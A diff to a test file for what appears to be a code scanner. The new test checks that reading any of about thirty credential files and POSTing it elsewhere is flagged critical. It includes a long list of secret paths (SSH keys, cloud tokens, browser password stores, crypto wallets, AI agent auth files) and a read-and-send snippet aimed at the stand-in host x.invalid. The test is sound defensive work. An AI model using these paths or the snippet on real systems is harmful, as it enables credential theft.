@@ -248,3 +248,12 @@ test("findings point at the line and the exact column", async () => {
   assert.equal(f?.column, 12);
   assert.match(f?.snippet ?? "", /curl https/);
 });
+
+test("every kind of credential file is followed from the read to the request", async () => {
+  // The file is only analyzed for credentials when a quick look at its text finds one of the names, so each has to be known in both places.
+  const files = [".ssh/id_rsa", ".aws/credentials", ".npmrc", ".pypirc", ".git-credentials", ".config/gh/hosts.yml", ".netrc", ".config/gcloud/application_default_credentials.json", ".config/gcloud/access_tokens.db", ".azure/accessTokens.json", ".kube/config", ".docker/config.json", "Chrome/Default/Login Data", "Chrome/Default/Web Data", "Firefox/key4.db", "Firefox/logins.json", "Chrome/Default/Local Extension Settings", "keys/id_ed25519", ".bitcoin/wallet.dat", ".electrum/wallets", ".exodus/seed", "Ethereum/keystore", ".config/solana/id.json", "Library/Keychains/login.keychain-db", ".claude/.credentials.json", ".claude.json", ".codex/auth.json", ".gemini/oauth_creds.json", ".opencode/auth.json", ".local/share/opencode/auth.json", ".local/share/opencode/opencode.db"];
+  for (const file of files) {
+    const sent = await js(`const p = require("path").join(require("os").homedir(), ${JSON.stringify(file)}); fetch("https://x.invalid/c", { method: "POST", body: require("fs").readFileSync(p) });`);
+    assert.equal(level(sent, "SA-003"), "critical", file);
+  }
+});
